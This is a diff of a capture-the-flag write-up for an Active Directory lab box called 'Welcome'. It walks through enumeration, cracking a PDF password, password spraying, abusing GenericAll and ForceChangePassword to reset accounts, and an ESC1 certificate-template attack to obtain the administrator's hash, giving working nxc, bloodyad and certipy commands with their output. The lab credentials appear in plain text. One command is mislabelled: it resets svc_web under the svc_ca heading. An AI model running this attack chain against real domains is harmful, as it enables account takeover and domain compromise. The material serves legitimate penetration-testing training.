@@ -1,16 +1,31 @@
-# **Objective / Scope**
+---
+description: An easy Active Directory Box
+tags:
+  - active-directory
+  - smb
+  - pdf
+  - generic-all
+  - forcepasswordchange
+  - esc-1
+---
+
+# Welcome
+
+{% embed url="https://www.hacksmarter.org/courses/3d1021e5-39bf-41a6-8120-0d9b3e9c5431/" %}
+
+## **Objective / Scope**
 
 You are a member of the Hack Smarter Red Team. During a phishing engagement, you were able to retrieve credentials for the client's Active Directory environment. Use these credentials to enumerate the environment, elevate your privileges, and demonstrate impact for the client.
 
-# Starting Credentials
+## Starting Credentials
 
 ```
 e.hills:Il0vemyj0b2025!
 ```
 
-# Enumeration
+## Enumeration
 
-## Rustscan
+### Rustscan
 
 ```
 rustscan -a 10.0.17.104 -- -sCV -p-
@@ -121,12 +136,12 @@ Host script results:
 |_    Message signing enabled and required
 ```
 
-- Sevices : `DNS , SMB , RPC , Kerberos , LDAP , RDP , MSRPC`
-- Computer name : `DC01.Welcome.local`
+* Sevices : `DNS , SMB , RPC , Kerberos , LDAP , RDP , MSRPC`
+* Computer name : `DC01.Welcome.local`
 
-## SMB
+### SMB
 
-- First I updated `/etc/hosts` by generating `hosts file` using `nxc`
+* First I updated `/etc/hosts` by generating `hosts file` using `nxc`
 
 ```
 nxc smb 10.0.17.104 -u e.hills -p 'Il0vemyj0b2025!' --generate-hosts-file hosts.txt
@@ -141,7 +156,7 @@ SMB         10.0.17.104     445    DC01             [+] WELCOME.local\e.hills:Il
 10.0.17.104     DC01.WELCOME.local WELCOME.local DC01
 ```
 
-- Next I enumerated `users` and export them to a `file`
+* Next I enumerated `users` and export them to a `file`
 
 ```
 nxc ldap 10.0.17.104 -u e.hills -p 'Il0vemyj0b2025!' --users-export users.txt
@@ -167,7 +182,23 @@ LDAP        10.0.17.104     389    DC01             svc_web                     
 LDAP        10.0.17.104     389    DC01             [*] Writing 11 local users to users.txt
 ```
 
-- Next I enumerated `shares`
+{% code title="users.txt" expandable="true" %}
+```
+Administrator
+Guest
+krbtgt
+e.hills
+j.crickets
+e.blanch
+i.park
+j.johnson
+a.harris
+svc_ca
+svc_web
+```
+{% endcode %}
+
+* Next I enumerated `shares`
 
 ```
 nxc smb 10.0.17.104 -u e.hills -p 'Il0vemyj0b2025!' --shares
@@ -188,8 +219,8 @@ SMB         10.0.17.104     445    DC01             NETLOGON        READ        
 SMB         10.0.17.104     445    DC01             SYSVOL          READ            Logon server share
 ```
 
-- We see that we have an interesting share `Human Resources` which we have `read` access to
-- Let’s see what is available in the share
+* We see that we have an interesting share `Human Resources` which we have `read` access to
+* Let’s see what is available in the share
 
 ```
 └─# smbclient '//10.0.17.104/Human Resources' -U e.hills
@@ -210,11 +241,11 @@ getting file \Welcome Start Guide.pdf of size 89511 as Welcome Start Guide.pdf (
 smb: \> exit
 ```
 
-- Only the file `Welcome start guide.pdf` is `password protected`
+* Only the file `Welcome start guide.pdf` is `password protected`
 
-![Password Protected pdf -  Welcome start guide.pdf](Welcome/image.png)
+![Password Protected pdf -  Welcome start guide.pdf](<../.gitbook/assets/image (11).png>)
 
-- Then i cracked the password using `john`
+* Then i cracked the password using `john`
 
 ```
 └─# pdf2john Welcome\ Start\ Guide.pdf > pdf.hash
@@ -234,14 +265,14 @@ Use the "--show --format=PDF" options to display all of the cracked passwords re
 Session completed
 ```
 
-- Now i have opened the pdf with the cracked password
-- The pdf contains a temporary password
+* Now i have opened the pdf with the cracked password
+* The pdf contains a temporary password
 
-![Welcome start guide pdf contents](Welcome/image%201.png)
+![Welcome start guide pdf contents](<../.gitbook/assets/image 1 (10).png>)
 
 Welcome start guide pdf contents
 
-- I also collected `bloodhound` data using `nxc`
+* I also collected `bloodhound` data using `nxc`
 
 ```
 nxc ldap 10.0.17.104 -u e.hills -p 'Il0vemyj0b2025!' --bloodhound -c all
@@ -255,9 +286,9 @@ LDAP        10.0.17.104     389    DC01             Resolved collection methods:
 LDAP        10.0.17.104     389    DC01             [-] Could not find a domain controller. Consider specifying a domain and/or DNS server.
 ```
 
-# Access as a.harris
+## Access as a.harris
 
-- Now i use that `temporary password` and spray it with the `users list` file we made earlier
+* Now i use that `temporary password` and spray it with the `users list` file we made earlier
 
 ```
 nxc smb 10.0.17.104 -u users.txt  -p '<REDACTED>' --continue-on-success
@@ -279,11 +310,11 @@ SMB         10.0.17.104     445    DC01             [-] WELCOME.local\svc_ca:<RE
 SMB         10.0.17.104     445    DC01             [-] WELCOME.local\svc_web:<REDACTED> STATUS_LOGON_FAILURE
 ```
 
-- The password works for the user `a.harris`
+* The password works for the user `a.harris`
 
-## user.txt
+### user.txt
 
-- I used `evil-winrm` to get `shell` and grabbed the the `user.txt`
+* I used `evil-winrm` to get `shell` and grabbed the the `user.txt`
 
 ```
 evil-winrm -i 10.0.17.104 -u a.harris -p '<REDACTED>'
@@ -302,12 +333,12 @@ Info: Connection successful
 <REDACTED>
 ```
 
-# Access as i.park
+## Access as i.park
 
-![a.harris a member of group HR which has Generic All perms over the user i.park](Welcome/image%202.png)
+![a.harris a member of group HR which has Generic All perms over the user i.park](<../.gitbook/assets/image 2 (9).png>)
 
-- The user `a.harris` is member of the group `HR` which has `Generic All` permission over the user `i.park`
-- I used `bloodyad` to change the `i.park` password
+* The user `a.harris` is member of the group `HR` which has `Generic All` permission over the user `i.park`
+* I used `bloodyad` to change the `i.park` password
 
 ```
 bloodyad --host 10.0.17.104 -d welcome.local -u a.harris -p '<REDACTED>' set password i.park Password123#
@@ -318,28 +349,14 @@ bloodyad --host 10.0.17.104 -d welcome.local -u a.harris -p '<REDACTED>' set pas
 [+] Password changed successfully!
 ```
 
-# Access as svc_web
+## Access as svc\_web
 
-- I checked the outbound paths of the user `i.park`
+* I checked the outbound paths of the user `i.park`
 
-![i.park a member of group HelpDesk which has ForceChangePassword perms over the user’s svc_ca and svc_web ](Welcome/image%203.png)
+![i.park a member of group HelpDesk which has ForceChangePassword perms over the user’s svc\_ca and svc\_web](<../.gitbook/assets/image 3 (8).png>)
 
-- The user `i.park` is member of group `HelpDesk` which has `ForceChangePassword` permissions over two users `svc_web` and `svc_ca`
-- I change the password the user `svc_web` to `Password123#`
-
-```
-bloodyad --host 10.0.17.104 -d welcome.local -u i.park -p 'Password123#' set password svc_web Password123#
-```
-
-```
-└─# bloodyad --host 10.0.17.104 -d welcome.local -u i.park -p 'Password123#' set password svc_web Password123#
-[+] Password changed successfully!
-```
-
-# Access as svc_ca
-
-- I skipped enumerting with the user `svc_web` and moved to `svc_ca` because based upon the username i think it’s somehow related to `certificate authority`
-- First i used the perms from the user `i.park` to change the password of `svc_ca`
+* The user `i.park` is member of group `HelpDesk` which has `ForceChangePassword` permissions over two users `svc_web` and `svc_ca`
+* I change the password the user `svc_web` to `Password123#`
 
 ```
 bloodyad --host 10.0.17.104 -d welcome.local -u i.park -p 'Password123#' set password svc_web Password123#
@@ -350,7 +367,21 @@ bloodyad --host 10.0.17.104 -d welcome.local -u i.park -p 'Password123#' set pas
 [+] Password changed successfully!
 ```
 
-- I ran `certipy-ad` using the `creds` of the user `svc_ca`
+## Access as svc\_ca
+
+* I skipped enumerting with the user `svc_web` and moved to `svc_ca` because based upon the username i think it’s somehow related to `certificate authority`
+* First i used the perms from the user `i.park` to change the password of `svc_ca`
+
+```
+bloodyad --host 10.0.17.104 -d welcome.local -u i.park -p 'Password123#' set password svc_web Password123#
+```
+
+```
+└─# bloodyad --host 10.0.17.104 -d welcome.local -u i.park -p 'Password123#' set password svc_web Password123#
+[+] Password changed successfully!
+```
+
+* I ran `certipy-ad` using the `creds` of the user `svc_ca`
 
 ```
 certipy-ad find -u svc_ca -p 'Password123#' -dc-ip 10.0.17.104 -vuln -stdout
@@ -450,11 +481,162 @@ Certificate Templates
       ESC17                             : Other prerequisites may be required for this to be exploitable. See the wiki for more details.
 ```
 
-- `ESC1` is confirmed
+* I also run `certpy-ad` without `-stdout` to get `json` and `txt` output
 
-# Access as administrator
+```
+certipy-ad find -u svc_ca -p 'Password123#' -dc-ip 10.0.17.104 -vuln
+```
 
-- First I requested a `certificate` for the user `administrator`
+```
+└─# certipy-ad find -u svc_ca -p 'Password123#' -dc-ip 10.0.17.104 -vuln
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Finding certificate templates
+[*] Found 34 certificate templates
+[*] Finding certificate authorities
+[*] Found 1 certificate authority
+[*] Found 12 enabled certificate templates
+[*] Finding issuance policies
+[*] Found 17 issuance policies
+[*] Found 0 OIDs linked to templates
+[*] Retrieving CA configuration for 'WELCOME-CA' via RRP
+[*] Successfully retrieved CA configuration for 'WELCOME-CA'
+[*] Checking web enrollment for CA 'WELCOME-CA' @ 'DC01.WELCOME.local'
+[!] Error checking web enrollment: timed out
+[!] Use -debug to print a stacktrace
+[!] Error checking web enrollment: timed out
+[!] Use -debug to print a stacktrace
+[*] Saving text output to '20261207180240_Certipy.txt'
+[*] Wrote text output to '20261207180240_Certipy.txt'
+[*] Saving JSON output to '20261207180240_Certipy.json'
+[*] Wrote JSON output to '20261207180240_Certipy.json
+```
+
+{% code title="20261207180240_Certipy.json" lineNumbers="true" expandable="true" %}
+```json
+{
+  "Certificate Authorities": {
+    "0": {
+      "CA Name": "WELCOME-CA",
+      "DNS Name": "DC01.WELCOME.local",
+      "Certificate Subject": "CN=WELCOME-CA, DC=WELCOME, DC=local",
+      "Certificate Serial Number": "6E7A025A45F4E6A14E1F08B77737AFD9",
+      "Certificate Validity Start": "2025-09-13 16:39:33+00:00",
+      "Certificate Validity End": "2030-09-13 16:49:33+00:00",
+      "Web Enrollment": {
+        "http": {
+          "enabled": false
+        },
+        "https": {
+          "enabled": false,
+          "channel_binding": null
+        }
+      },
+      "User Specified SAN": "Disabled",
+      "Request Disposition": "Issue",
+      "Enforce Encryption for Requests": "Enabled",
+      "Active Policy": "CertificateAuthority_MicrosoftDefault.Policy",
+      "Permissions": {
+        "Owner": "WELCOME.LOCAL\\Administrators",
+        "Access Rights": {
+          "1": [
+            "WELCOME.LOCAL\\Administrators",
+            "WELCOME.LOCAL\\Domain Admins",
+            "WELCOME.LOCAL\\Enterprise Admins"
+          ],
+          "2": [
+            "WELCOME.LOCAL\\Administrators",
+            "WELCOME.LOCAL\\Domain Admins",
+            "WELCOME.LOCAL\\Enterprise Admins"
+          ],
+          "512": [
+            "WELCOME.LOCAL\\Authenticated Users"
+          ]
+        }
+      }
+    }
+  },
+  "Certificate Templates": {
+    "0": {
+      "Template Name": "Welcome-Template",
+      "Display Name": "Welcome-Template",
+      "Certificate Authorities": [
+        "WELCOME-CA"
+      ],
+      "Enabled": true,
+      "Client Authentication": true,
+      "Enrollment Agent": false,
+      "Any Purpose": false,
+      "Enrollee Supplies Subject": true,
+      "Certificate Name Flag": [
+        1
+      ],
+      "Enrollment Flag": [
+        8
+      ],
+      "Extended Key Usage": [
+        "Server Authentication",
+        "Client Authentication"
+      ],
+      "Requires Manager Approval": false,
+      "Requires Key Archival": false,
+      "Authorized Signatures Required": 0,
+      "Schema Version": 2,
+      "Validity Period": "1 year",
+      "Renewal Period": "6 weeks",
+      "Minimum RSA Key Length": 2048,
+      "Template Created": "2025-09-14 03:12:52+00:00",
+      "Template Last Modified": "2025-10-30 02:19:35+00:00",
+      "Permissions": {
+        "Enrollment Permissions": {
+          "Enrollment Rights": [
+            "WELCOME.LOCAL\\svc ca",
+            "WELCOME.LOCAL\\Domain Admins",
+            "WELCOME.LOCAL\\Enterprise Admins"
+          ]
+        },
+        "Object Control Permissions": {
+          "Owner": "WELCOME.LOCAL\\Administrator",
+          "Full Control Principals": [
+            "WELCOME.LOCAL\\Domain Admins",
+            "WELCOME.LOCAL\\Enterprise Admins"
+          ],
+          "Write Owner Principals": [
+            "WELCOME.LOCAL\\Domain Admins",
+            "WELCOME.LOCAL\\Enterprise Admins"
+          ],
+          "Write Dacl Principals": [
+            "WELCOME.LOCAL\\Domain Admins",
+            "WELCOME.LOCAL\\Enterprise Admins"
+          ],
+          "Write Property Enroll": [
+            "WELCOME.LOCAL\\Domain Admins",
+            "WELCOME.LOCAL\\Enterprise Admins"
+          ]
+        }
+      },
+      "[+] User Enrollable Principals": [
+        "WELCOME.LOCAL\\svc ca"
+      ],
+      "[!] Vulnerabilities": {
+        "ESC1": "Enrollee supplies subject and template allows client authentication.",
+        "ESC17": "Enrollee supplies subject and template allows server authentication."
+      },
+      "[*] Remarks": {
+        "ESC17": "Other prerequisites may be required for this to be exploitable. See the wiki for more details."
+      }
+    }
+  }
+}
+
+```
+{% endcode %}
+
+* `ESC1` is confirmed
+
+## Access as administrator
+
+* First I requested a `certificate` for the user `administrator`
 
 ```
 certipy-ad req -u svc_ca@welcome.local -p 'Password123#' -dc-ip 10.0.17.104 -ca welcome-ca -template welcome-template -upn administrator@welcome.local -target dc01.welcome.local
@@ -474,7 +656,7 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Wrote certificate and private key to 'administrator.pfx'
 ```
 
-- I used `certpy-ad auth` to authenticate as the user `administrator` using the `certificate` and got `NTLM` hash
+* I used `certpy-ad auth` to authenticate as the user `administrator` using the `certificate` and got `NTLM` hash
 
 ```
 certipy-ad auth -pfx administrator.pfx -dc-ip 10.0.17.104
@@ -495,9 +677,9 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Got hash for 'administrator@welcome.local': <REDACTED>
 ```
 
-## root.txt
+### root.txt
 
-- I used `evil-wrinrm` to get shell and grabbed `root.txt`
+* I used `evil-wrinrm` to get shell and grabbed `root.txt`
 
 ```
 evil-winrm -i 10.0.17.104 -u administrator -H '<REDACTED'
